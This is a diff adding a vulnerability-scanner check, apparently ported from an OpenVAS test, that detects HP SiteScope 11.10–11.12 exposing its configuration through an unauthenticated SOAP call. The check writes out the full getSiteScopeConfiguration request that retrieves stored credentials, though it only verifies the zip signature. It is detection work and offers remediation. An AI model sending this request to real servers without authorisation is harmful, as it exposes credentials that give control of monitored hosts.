@@ -1,0 +1,97 @@
+# HP SiteScope 11.10-11.12 — unauthenticated SOAP API, getSiteScopeConfiguration
+# configuration export (the SOAP bug family fixed with BID 55269, ZDI-CAN-146x).
+#
+# SiteScope exposes Apache Axis SOAP services under /SiteScope/services/. In 11.10-11.12 they
+# accept calls without authentication; APISiteScopeImpl.getSiteScopeConfiguration returns the whole
+# SiteScope configuration (monitors, stored credentials) as a zip attachment of a MIME multipart
+# reply, which in turn lets an attacker run code through the monitored hosts' credentials.
+#
+# Detection, per base path (/SiteScope, then the web root), stopping at the first finding:
+# POST the getSiteScopeConfiguration envelope (the same one the reference check sends). The reply
+# must be a 200 whose SOAP part holds getSiteScopeConfigurationReturn href="cid:<ID>" and whose
+# attachment part with Content-Id <ID> starts with the zip signature "PK". Read-only: the archive
+# is only checked for its signature and never stored or echoed in the finding.
+#
+# No CVE is attached: NVD describes the six BID 55269 SOAP bugs (CVE-2012-3259..3264) as
+# "unspecified" and does not say which one is this operation.
+#
+# Source: OpenVAS/Greenbone NVT 2012/gb_sitescope_getSiteScopeConfiguration.nasl
+# (OID 1.3.6.1.4.1.25623.1.0.103603, GPL-2.0-only). Beyond the NVT: it only runs where its
+# product detection found SiteScope; this feed probes /SiteScope and the web root directly and
+# requires the zip signature inside the attachment that the SOAP reply points to.
+uid: 0b1c8396-1ce3-4ebb-b495-4813297bd34f
+name: "HP SiteScope SOAP getSiteScopeConfiguration unauthenticated configuration export"
+description: |
+  HP SiteScope 11.10 to 11.12 accepts calls to its Apache Axis SOAP services without
+  authentication. The getSiteScopeConfiguration operation of the APISiteScopeImpl service returns
+  the complete SiteScope configuration, including stored credentials, as a zip attachment. This
+  check POSTs a getSiteScopeConfiguration SOAP call to /SiteScope/services/APISiteScopeImpl and to
+  /services/APISiteScopeImpl, and reports the host when the 200 reply points (href="cid:...") to a
+  MIME attachment that begins with the zip signature. The request only reads; the archive is not
+  stored or reproduced anywhere, and nothing is written on the target.
+cves: []
+severity: critical
+category: rce
+confidence_base: 0.30
+tags: [hp, sitescope, soap, axis, unauthenticated, config-disclosure, intrusive]
+services: [http, https, http-proxy]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.zerodayinitiative.com/advisories/ZDI-12-174/"
+  - "https://www.securityfocus.com/bid/55269"
+
+steps:
+  # Every step up to `report` runs once per base path (loop group); the stored result is
+  # pre-initialised so a failed request leaves an empty body instead of an unset variable.
+  - id: init-cfg-resp
+    action: set_var
+    var_name: cfg_resp
+    var_value: {status: 0, body: ""}
+    loop:
+      var: sitescope_dir
+      over: ["/SiteScope", ""]
+
+  - id: get-config
+    action: http_request
+    method: POST
+    port: "{{port}}"
+    path: "{{sitescope_dir}}/services/APISiteScopeImpl"
+    headers:
+      SOAPAction: '""'
+      Content-Type: "text/xml; charset=UTF-8"
+    body: "<?xml version='1.0' encoding='UTF-8'?>\r\n<wsns0:Envelope\r\nxmlns:wsns1='http://www.w3.org/2001/XMLSchema-instance'\r\nxmlns:xsd='http://www.w3.org/2001/XMLSchema'\r\nxmlns:wsns0='http://schemas.xmlsoap.org/soap/envelope/'\r\n>\r\n<wsns0:Body\r\nwsns0:encodingStyle='http://schemas.xmlsoap.org/soap/encoding/'\r\n>\r\n<impl:getSiteScopeConfiguration\r\nxmlns:impl='http://Api.freshtech.COM'\r\n></impl:getSiteScopeConfiguration>\r\n</wsns0:Body>\r\n</wsns0:Envelope>\r\n"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: cfg_resp
+
+  # The attachment named by the SOAP part's href must begin with the zip signature.
+  - id: archive-check
+    action: script
+    store_as: arch
+    code: |
+      let out = #{ ok: false };
+      if cfg_resp.status == 200 && type_of(cfg_resp.body) == "string" {
+        let m = eregmatch("getSiteScopeConfigurationReturn[^>]*href=\"cid:([A-Za-z0-9._@-]+)\"", cfg_resp.body);
+        if type_of(m) == "array" && m.len() >= 2 {
+          let at = "<" + m[1] + ">\r\n\r\nPK";
+          if stridx(cfg_resp.body, at) >= 0 { out.ok = true; }
+        }
+      }
+      out
+
+  - id: report
+    action: match
+    source: cfg_resp.status
+    pattern: "^200$"
+    condition: "arch.ok == true"
+    on_match:
+      finding:
+        title: "HP SiteScope SOAP getSiteScopeConfiguration answers without authentication"
+        description: "The unauthenticated SOAP call getSiteScopeConfiguration on {{sitescope_dir}}/services/APISiteScopeImpl returned the SiteScope configuration as a zip attachment. The export holds the monitors' settings and stored credentials, so anyone who can reach the service can take over the monitored hosts."
+        remediation: "Upgrade HP SiteScope to a release that requires authentication for its SOAP API (the BID 55269 fix), and restrict network access to the SiteScope web interface."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "POST {{sitescope_dir}}/services/APISiteScopeImpl getSiteScopeConfiguration returned 200 with a zip attachment (PK signature) and no authentication."
+      stop: true
